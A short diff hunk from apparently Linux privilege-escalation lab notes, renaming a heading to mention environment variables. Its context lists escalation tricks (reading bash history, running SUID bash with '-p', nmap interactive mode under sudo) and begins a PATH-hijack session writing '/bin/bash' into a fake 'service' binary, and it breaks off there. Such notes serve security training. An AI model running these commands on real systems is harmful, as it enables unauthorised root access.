@@ -23,7 +23,7 @@ cat ~/.bash_history
 * Exploit `ls -l /bin/bash` `/bin/bash -p`
 * `apt list --upgradable`
 * Worth to mention, try both with/without `sudo`. Like `nmap --interactive`
-### Missing part from the above lab
+### Missing part from the above lab. Environment variables
 ```
 user@debian:~$ echo "/bin/bash" > service
 user@debian:~$ chmod +x service 
